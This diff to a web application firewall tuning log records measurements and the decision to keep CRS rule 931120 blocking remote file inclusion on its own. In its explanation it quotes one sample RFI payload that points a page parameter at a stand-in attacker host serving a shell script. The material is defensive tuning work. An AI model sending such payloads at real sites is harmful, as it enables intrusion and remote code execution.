@@ -1250,9 +1250,50 @@ What was left, and why:
   the other rules that block alone, refusing alone on `val` attacks /
   `benign_full`: the LFI rules 930 614 / 57 (930130 340 / 27, 930120 61 /
   21), Java 944 72 / 0, 920420 6 / 448, 911100 0 / 159, 920450 0 / 68,
-  920480 0 / 57, 920440 5 / 24. Letting 931120 score and log only would
-  cost one attack for 90 false positives; that is a change of the
-  combination's structure, left for a decision.
+  920480 0 / 57, 920440 5 / 24. Letting 931120 score and log only was
+  measured and rejected
+  ([931120 keeps blocking alone](#931120-keeps-blocking-alone-2026-12-30)).
+
+### 931120 keeps blocking alone (2026-12-30)
+
+CRS rule 931120 ("URL payload used with trailing question mark") matches
+a parameter whose value is a URL ending in `?`. Remote file inclusion
+payloads end that way to cut off what the application appends to the
+included path (`?page=http://evil.example/shell.txt?`), and so do
+analytics beacons carrying the page's address (`dl=https://shop.example/?`)
+and tracking-pixel URLs. It blocks alone in the default combination, with
+the other RFI rules.
+
+**The candidate measured:** 931120 scores and logs only (taken out of the
+rules that block alone in `crs-semantic.conf`; 931100, 931110 and
+931130/931131 still block alone). With the regression check on v2.1,
+every source counted, against the baseline at `2533584f`:
+
+| Slice | 931120 blocks alone | 931120 scores only |
+| --- | ---: | ---: |
+| `val/attacks_in_scope` TPR | 92.868% | 92.865% (1 request, a `crs_regression` probe) |
+| `minimal_probe` / `strong_construct` | 43.491 / 96.338% | 43.442 / 96.338% |
+| `val/benign_hard` FPR | 0.821% | 0.810% (4 requests) |
+| `val/benign_full` FPR | 1.402% | 1.318% (90 requests) |
+| `eval_temporal`, `api_security` | | unchanged |
+
+**Why it was rejected (security first):** at the default paranoia level 1
+931120 is the only rule that refuses the textbook inclusion of a remote
+script by domain name, `?page=http://evil.example/shell.txt?`. 931100
+refuses only URLs to IP addresses, 931110 only known include parameter
+names, 931130 (any off-domain link) runs from paranoia level 2, and the
+semantic engine has no reading of remote inclusion (an external URL in a
+parameter is ordinary). Without 931120 blocking alone, that attack class
+passes. The one-for-ninety trade looked cheap only because wafi-datasets
+holds few remote-inclusion attacks. The test
+`rfi_shapes_and_the_rules_that_refuse_them`
+(`crates/wafi-core/src/security/waf_tuning.rs`) pins which rule refuses
+which shape, the beacon included.
+
+A narrower variant is a candidate for after the release: 931120 keeps
+blocking alone when the URL names a script or text file (`.php`, `.txt`,
+`.inc`, `.sh`, ...), the shape an inclusion needs, and only scores for
+page and image URLs (issue #184).
 
 ### Reproducing it
 
